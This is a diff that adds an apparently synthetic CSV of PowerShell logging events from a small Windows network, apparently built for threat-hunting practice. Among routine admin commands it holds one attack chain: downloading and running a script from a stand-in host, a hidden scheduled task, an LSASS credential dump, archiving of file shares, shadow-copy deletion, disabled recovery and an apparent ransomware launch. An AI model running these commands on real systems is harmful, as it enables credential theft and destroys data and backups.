@@ -1,0 +1,101 @@
+﻿timestamp_utc,event_id,hostname,username,command
+2026-12-10 07:13:52,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 07:17:35,4104,WS-SAL-03,s.richter,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 07:33:22,4104,WS-ENG-04,l.wagner,Get-Printer
+2026-12-10 07:33:57,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 07:40:26,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 07:58:48,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 08:15:26,4104,WS-FIN-09,a.kaya,Get-Process | Sort-Object CPU -Descending
+2026-12-10 08:16:59,4104,WS-ENG-04,l.wagner,Get-HotFix
+2026-12-10 08:17:36,4104,WS-FIN-07,j.becker,gpupdate /force
+2026-12-10 08:22:45,4104,WS-FIN-07,j.becker,Get-Process | Sort-Object CPU -Descending
+2026-12-10 08:33:14,4104,WS-ENG-04,l.wagner,Get-Date
+2026-12-10 08:41:22,4104,WS-FIN-07,j.becker,Get-ChildItem C:\Temp
+2026-12-10 08:51:24,4104,WS-ENG-04,l.wagner,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 08:51:56,4104,WS-FIN-09,a.kaya,Get-Printer
+2026-12-10 08:52:43,4104,WS-SAL-03,s.richter,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 09:07:38,4104,WS-FIN-07,j.becker,Get-Process | Sort-Object CPU -Descending
+2026-12-10 09:26:01,4104,WS-ENG-11,t.hoffmann,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 09:47:16,4104,WS-ENG-11,t.hoffmann,Get-ChildItem C:\Temp
+2026-12-10 09:48:10,4104,WS-ENG-04,l.wagner,Get-ChildItem C:\Temp
+2026-12-10 10:24:18,4104,WS-HR-02,m.schulz,gpupdate /force
+2026-12-10 10:27:52,4104,WS-ENG-11,t.hoffmann,gpupdate /force
+2026-12-10 10:28:01,4104,WS-FIN-09,a.kaya,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 10:34:57,4104,WS-ENG-11,t.hoffmann,Get-EventLog -LogName System -Newest 50
+2026-12-10 10:36:08,4104,WS-SAL-03,s.richter,Import-Module ActiveDirectory
+2026-12-10 10:52:14,4104,WS-ENG-04,l.wagner,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 11:00:14,4104,WS-FIN-09,a.kaya,Get-HotFix
+2026-12-10 11:09:32,4104,WS-FIN-07,j.becker,Get-Process | Sort-Object CPU -Descending
+2026-12-10 11:19:54,4104,WS-SAL-03,s.richter,gpupdate /force
+2026-12-10 11:32:42,4104,WS-SAL-03,s.richter,Get-Process | Sort-Object CPU -Descending
+2026-12-10 11:37:22,4104,WS-ENG-04,l.wagner,Get-Printer
+2026-12-10 11:40:00,4104,WS-ENG-11,t.hoffmann,Get-Printer
+2026-12-10 11:55:18,4104,WS-SAL-03,s.richter,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 12:07:14,4104,WS-HR-02,m.schulz,Get-ChildItem C:\Temp
+2026-12-10 12:17:29,4104,WS-HR-02,m.schulz,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 12:19:23,4104,WS-ENG-04,l.wagner,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 12:21:02,4104,WS-ENG-04,l.wagner,Get-Printer
+2026-12-10 12:31:49,4104,WS-FIN-07,j.becker,Import-Module ActiveDirectory
+2026-12-10 12:43:02,4104,WS-HR-02,m.schulz,gpupdate /force
+2026-12-10 13:15:15,4104,WS-HR-02,m.schulz,Get-HotFix
+2026-12-10 13:24:43,4104,WS-FIN-09,a.kaya,Import-Module ActiveDirectory
+2026-12-10 13:28:46,4104,WS-ENG-11,t.hoffmann,Get-Printer
+2026-12-10 13:35:51,4104,WS-FIN-09,a.kaya,Get-EventLog -LogName System -Newest 50
+2026-12-10 13:42:42,4104,WS-FIN-07,j.becker,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 13:45:16,4104,WS-ENG-11,t.hoffmann,Get-Process | Sort-Object CPU -Descending
+2026-12-10 14:04:06,4104,WS-FIN-07,j.becker,Get-HotFix
+2026-12-10 14:08:45,4104,WS-ENG-04,l.wagner,Get-Printer
+2026-12-10 14:10:18,4104,WS-FIN-07,j.becker,Get-EventLog -LogName System -Newest 50
+2026-12-10 14:20:03,4104,WS-FIN-07,j.becker,Compress-Archive -Path C:\Users\j.becker\Documents\Invoices -DestinationPath C:\Users\j.becker\Desktop\invoices.zip
+2026-12-10 14:21:46,4104,WS-FIN-09,a.kaya,Get-EventLog -LogName System -Newest 50
+2026-12-10 14:37:51,4104,WS-ENG-11,t.hoffmann,gpupdate /force
+2026-12-10 14:38:25,4104,WS-FIN-09,a.kaya,Get-Date
+2026-12-10 14:45:25,4104,WS-SAL-03,s.richter,gpupdate /force
+2026-12-10 14:58:04,4104,WS-FIN-07,j.becker,Get-Date
+2026-12-10 15:02:51,4104,WS-ENG-11,t.hoffmann,Get-HotFix
+2026-12-10 15:05:51,4104,WS-ENG-11,t.hoffmann,Import-Module ActiveDirectory
+2026-12-10 15:19:26,4104,WS-FIN-07,j.becker,gpupdate /force
+2026-12-10 15:32:45,4104,WS-FIN-09,a.kaya,Get-Printer
+2026-12-10 15:32:46,4104,WS-ENG-11,t.hoffmann,Get-EventLog -LogName System -Newest 50
+2026-12-10 15:48:40,4104,WS-ENG-04,l.wagner,Get-Process | Sort-Object CPU -Descending
+2026-12-10 15:51:59,4104,WS-ENG-04,l.wagner,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 15:54:23,4104,WS-FIN-09,a.kaya,Get-Date
+2026-12-10 16:40:51,4104,WS-SAL-03,s.richter,IEX (Get-Content \\SRV-APP01\scripts\map-drives.ps1 -Raw)
+2026-12-10 16:41:14,4104,WS-FIN-07,j.becker,Get-EventLog -LogName System -Newest 50
+2026-12-10 17:03:08,4104,WS-SAL-03,s.richter,Get-Process | Sort-Object CPU -Descending
+2026-12-10 17:14:17,4104,WS-HR-02,m.schulz,Get-EventLog -LogName System -Newest 50
+2026-12-10 17:19:41,4104,WS-FIN-09,a.kaya,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 17:26:07,4104,WS-FIN-07,j.becker,Get-HotFix
+2026-12-10 17:32:36,4104,WS-HR-02,m.schulz,Get-ChildItem C:\Temp
+2026-12-10 17:44:21,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 17:50:57,4104,WS-HR-02,m.schulz,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-10 17:51:36,4104,WS-ENG-04,l.wagner,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 17:56:22,4104,WS-ENG-04,l.wagner,Get-EventLog -LogName System -Newest 50
+2026-12-10 18:33:47,4104,WS-FIN-09,a.kaya,Import-Module ActiveDirectory
+2026-12-10 19:09:12,4104,SRV-APP01,adm.krueger,Restart-Service -Name 'W3SVC'  # change CHG-4471
+2026-12-10 20:49:31,4104,WS-HR-02,m.schulz,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 20:51:30,4104,WS-ENG-04,l.wagner,Get-ChildItem C:\Temp
+2026-12-10 22:33:12,4104,WS-ENG-11,t.hoffmann,whoami /all
+2026-12-10 22:34:40,4104,WS-ENG-11,t.hoffmann,"net group ""Domain Admins"" /domain"
+2026-12-10 22:36:02,4104,WS-ENG-11,t.hoffmann,"Get-ADComputer -Filter * | Select-Object Name,OperatingSystem"
+2026-12-10 22:47:51,4104,WS-ENG-11,t.hoffmann,IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-check.example/u.ps1')
+2026-12-10 22:49:10,4104,WS-ENG-11,t.hoffmann,"schtasks /create /tn ""OneDrive Sync Helper"" /tr ""powershell -w hidden -File C:\ProgramData\cache\u.ps1"" /sc minute /mo 10"
+2026-12-10 23:18:26,4104,WS-ENG-11,t.hoffmann,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <lsass_pid> C:\ProgramData\cache\d.dmp full"
+2026-12-10 23:23:44,4104,WS-FIN-07,j.becker,Get-Service | Where-Object Status -eq 'Running'
+2026-12-10 23:31:31,4104,WS-SAL-03,s.richter,Get-Printer
+2026-12-10 23:43:09,4104,WS-FIN-07,j.becker,gpupdate /force
+2026-12-10 23:46:38,4104,WS-HR-02,m.schulz,Get-Printer
+2026-12-10 23:47:05,4104,SRV-FILE01,adm.krueger,Get-ChildItem D:\Shares -Recurse | Measure-Object -Property Length -Sum
+2026-12-10 23:54:33,4104,SRV-FILE01,adm.krueger,"Compress-Archive -Path D:\Shares\Finance,D:\Shares\Engineering -DestinationPath C:\ProgramData\cache\q4.zip"
+2026-12-11 00:20:02,4104,WS-SAL-03,s.richter,Get-Printer
+2026-12-11 00:52:55,4104,WS-FIN-09,a.kaya,gpupdate /force
+2026-12-11 01:12:44,4104,SRV-FILE01,adm.krueger,Remove-Item C:\ProgramData\cache\q4.zip -Force
+2026-12-11 01:24:02,4104,SRV-BKP01,adm.krueger,Stop-Service -Name 'BackupAgent' -Force
+2026-12-11 01:31:19,4104,SRV-FILE01,adm.krueger,vssadmin.exe delete shadows /all /quiet
+2026-12-11 01:32:00,4104,SRV-FILE01,adm.krueger,bcdedit /set {default} recoveryenabled No
+2026-12-11 01:42:37,4104,SRV-FILE01,adm.krueger,Start-Process C:\ProgramData\cache\svchost32.exe -ArgumentList '-path D:\Shares'
+2026-12-11 01:58:11,4104,SRV-FILE01,adm.krueger,Get-ChildItem D:\Shares -Recurse -Filter *.falk | Measure-Object
+2026-12-11 02:44:19,4104,WS-FIN-09,a.kaya,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-11 03:57:04,4104,WS-ENG-04,l.wagner,Get-Printer
+2026-12-11 04:11:21,4104,WS-FIN-09,a.kaya,Test-NetConnection SRV-FILE01 -Port 445
+2026-12-11 04:57:48,4104,WS-ENG-11,t.hoffmann,Import-Module ActiveDirectory
